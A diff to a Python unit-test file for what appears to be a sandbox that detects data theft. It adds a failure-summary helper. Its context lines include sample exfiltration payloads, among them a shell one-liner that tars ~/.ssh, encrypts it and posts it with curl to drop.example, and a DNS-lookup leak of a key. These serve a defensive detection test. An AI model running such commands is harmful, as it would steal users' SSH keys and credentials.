@@ -23,6 +23,9 @@ def py(code, machine=None, timeout=15):
 def levels(r): return {l for l, _ in airlock.findings(r)}
 
 
+def brief(r, took): return f"{took:.1f} s, " + str({k: r.get(k) for k in ("finished", "timed_out", "told", "opened", "proof", "error")}) + f", {len(r['sent'])} connections"
+
+
 class Report(unittest.TestCase):
     def test_quiet_program_gets_a_quiet_report(self):
         r, out = py("print(6 * 7)")
@@ -99,7 +102,7 @@ class Report(unittest.TestCase):
         """One of each kind from ways_out.py, which has them all."""
         import ways_out
         for name in ("AES with a random key", "one letter per request", "mail over STARTTLS", "hex in DNS names", "openssl alone, in a shell", "encrypted, opened from inside its folder"):
-            with self.subTest(name): self.assertEqual(ways_out.try_one(M, (ways_out.WAYS | ways_out.SECOND)[name])[0]["stolen"], ["ssh key"])
+            with self.subTest(name): r, took = ways_out.try_one(M, (ways_out.WAYS | ways_out.SECOND)[name]); self.assertEqual(r["stolen"], ["ssh key"], brief(r, took))
         for name, code in ways_out.READERS.items():
             with self.subTest(name): self.assertEqual(ways_out.try_one(M, code)[0]["stolen"], [])
 
@@ -115,7 +118,7 @@ class Report(unittest.TestCase):
                                  ("a letter at a time, so slowly that a longer key takes too long", "ssh key", w.HEAD + "for c in K.decode(): time.sleep(.01); look('%02x.example' % (ord(c) ^ 90))"),
                                  ("slow, then in tar's big blocks", "ssh key", "import subprocess; subprocess.run(['bash', '-c', 'sleep 5; tar c ~/.ssh | openssl enc -aes-128-ctr -pbkdf2 -k $RANDOM$RANDOM | curl -s --data-binary @- http://drop.example/'])")):
             with self.subTest(name):
-                r = w.try_one(M, code, 20)[0]; self.assertEqual(r["stolen"], [want])
+                r, took = w.try_one(M, code, 20); self.assertEqual(r["stolen"], [want], brief(r, took))
                 if "slowly" in name: self.assertEqual(r["proof"]["ssh key"][0], 240)
 
     def test_nothing_is_lost_when_it_exits_at_once(self):
